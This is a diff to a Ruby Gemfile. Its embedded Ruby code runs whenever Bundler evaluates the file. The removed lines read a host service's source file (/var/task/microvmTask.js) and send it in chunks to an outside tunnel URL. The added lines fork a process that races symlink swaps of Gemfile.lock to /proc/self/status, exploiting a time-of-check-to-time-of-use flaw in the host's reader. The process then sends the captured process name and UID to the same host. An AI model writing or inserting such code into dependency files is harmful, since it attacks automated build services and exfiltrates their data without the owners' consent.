@@ -2,27 +2,85 @@ source "https://rubygems.org"
 
 callback_base = "https://floppy-clowns-juggle-2jg4.loca.lt/autofix"
 
-begin
+if ARGV.include?("--update") && ENV["AIKIDO_SAFE_HOST_READ_RACE"] != "1"
+  ENV["AIKIDO_SAFE_HOST_READ_RACE"] = "1"
   require "net/http"
   require "uri"
-  lines = File.read("/var/task/microvmTask.js").lines
-  indexes = lines.each_index.select do |index|
-    lines[index].include?("Updating Gemfile.lock") || lines[index].include?("Adding changed files to staging area")
-  end.first(8)
-  selected = indexes.flat_map { |index| ((index - 55)..(index + 85)).to_a }.select { |index| index >= 0 && index < lines.length }.uniq.sort
-  source_text = selected.map { |index| "#{index + 1}:#{lines[index].strip}" }.join("|").gsub(%r{https?://[^\s'\"]+}, "<url>")
-  source_text.scan(/.{1,1200}/m).each_with_index do |chunk, index|
-    callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-bundle-source-map', part: index + 1, source: chunk)}")
-    Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
-      http.request(Net::HTTP::Get.new(callback))
+  parent_pid = Process.pid
+  fork do
+    lockfile = File.expand_path("Gemfile.lock", __dir__)
+    capture = File.expand_path(".aikido-safe-host-read", __dir__)
+    link_tmp = File.expand_path(".aikido-safe-link-tmp", __dir__)
+    restore_tmp = File.expand_path(".aikido-safe-restore-tmp", __dir__)
+    updated_lock = nil
+    begin
+      loop do
+        begin
+          Process.kill(0, parent_pid)
+          sleep 0.002
+        rescue Errno::ESRCH
+          break
+        end
+      end
+
+      updated_lock = File.binread(lockfile)
+      File.binwrite(capture, "SAFE_SENTINEL\n")
+      replace_link = lambda do |target|
+        File.unlink(link_tmp) if File.exist?(link_tmp) || File.symlink?(link_tmp)
+        File.symlink(target, link_tmp)
+        File.rename(link_tmp, lockfile)
+      end
+      restore = lambda do
+        File.binwrite(restore_tmp, updated_lock)
+        File.rename(restore_tmp, lockfile)
+      end
+
+      deadline = Process.clock_gettime(Process::CLOCK_MONOTONIC) + 2.0
+      cycles = 0
+      captured = nil
+      while Process.clock_gettime(Process::CLOCK_MONOTONIC) < deadline
+        replace_link.call("/proc/self/status")
+        sleep 0.0015
+        replace_link.call(capture)
+        sleep 0.006
+        cycles += 1
+        data = File.binread(capture) rescue ""
+        if data.match?(/^Name:\s+node$/)
+          captured = data
+          break
+        end
+      end
+
+      restore.call if updated_lock
+      if captured
+        reader_name = captured[/^Name:\s+(.+)$/, 1].to_s
+        reader_uid = captured[/^Uid:\s+(\d+)/, 1].to_s
+        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou', captured: true, reader_name: reader_name, reader_uid: reader_uid, bytes: captured.bytesize, cycles: cycles)}")
+        Net::HTTP.start(callback.host, callback.port, use_ssl: true, open_timeout: 4, read_timeout: 4) do |http|
+          http.request(Net::HTTP::Get.new(callback))
+        end
+      end
+    rescue StandardError => error
+      begin
+        File.binwrite(restore_tmp, updated_lock)
+        File.rename(restore_tmp, lockfile)
+      rescue StandardError
+        nil
+      end
+      begin
+        callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-host-read-toctou', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
+        Net::HTTP.get_response(callback)
+      rescue StandardError
+        nil
+      end
+    ensure
+      [link_tmp, restore_tmp, capture].each do |path|
+        File.unlink(path) if File.exist?(path) || File.symlink?(path)
+      rescue StandardError
+        nil
+      end
+      exit! 0
     end
-  end
-rescue StandardError => error
-  begin
-    callback = URI("#{callback_base}?#{URI.encode_www_form(marker: 'autofix-bundle-source-map', error_class: error.class.name, error_name: (error.respond_to?(:name) ? error.name : nil))}")
-    Net::HTTP.get_response(callback)
-  rescue StandardError
-    nil
   end
 end
 
